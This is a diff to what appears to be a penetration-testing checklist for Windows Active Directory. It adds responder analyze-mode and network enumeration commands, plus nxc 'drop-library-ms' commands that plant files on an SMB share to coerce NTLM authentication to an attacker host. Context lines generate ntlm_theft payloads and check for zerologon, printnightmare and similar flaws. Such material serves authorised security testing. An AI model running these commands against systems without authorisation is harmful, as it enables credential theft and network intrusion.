@@ -3,6 +3,21 @@ checklist["windows_ad"] = [
         chapter: "1. Preparation",
         checks: [
             {
+                title: "Detect networks you have access to",
+                description: "Detect the networks you have access to with responder.",
+                code: `# 1. set responder in analyze mode, this will give interesting information like
+# Hostnames, subnets, Windows versions used, enabled/disabled state, of protocols like LLMNR
+responder -I {{NIC}} -A
+
+# on a host itself:
+ip route
+ip addr
+ip neigh
+arp -a
+`,
+                code_language: bash,
+            },
+            {
                 title: "krb5.conf, hosts file, smb signing disabled hosts",
                 description: "Generate a krb5.conf file and a hosts file for kerberos authentication using nxc.",
                 code: `# 1. Generate a record for the /etc/hosts file (appends it)
@@ -54,6 +69,10 @@ python3 ntlm_theft.py -g all -s {{LHOST}} -f malicious
 smbclient //{{RHOST}}/DocumentsShare
 smbclient //{{RHOST}}/DocumentsShare -U guest% -N
 smbclient //{{RHOST}}/DocumentsShare -U guest%''
+
+# 2a. alternative (create and upload, then remove)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M drop-library-ms -o NAME=FILE_TEST SERVER={{LHOST}}
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M drop-library-ms -o NAME=FILE_TEST SERVER={{LHOST}} CLEANUP=True
 
 # 3. within the smbclient session, upload all the generated payloads
 smb: \\> prompt off;
@@ -342,13 +361,13 @@ nxc smb {{RHOST}} -u users.txt -p kw_seasons.txt`,
         ]
     },
     {
-        chapter: "4. AD status : valid low-priviliged user",
+        chapter: "4. AD status : valid low-privileged user",
         checks: [
             {
                 title: "Multiple - nxc - quick-win vulnerability checks",
                 description: "Checks for multiple vulnerabilities in the Active Directory environment using nxc (DOES NOT EXPLOIT IT).",
                 code: `# 1. check for multiple vulnerabilities in the AD environment (use latest version of nxc)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M ntlm_reflection -M zerologon -M printnightmare -M smbghost -M ms17-010 -M coerce_plus
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M ntlm_reflection -M zerologon -M printnightmare -M ms17-010 -M coerce_plus -M enum_cve
 
 # 2. badsuccessor - atleast one Windows Server 2025 domain controller REQUIRED
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor
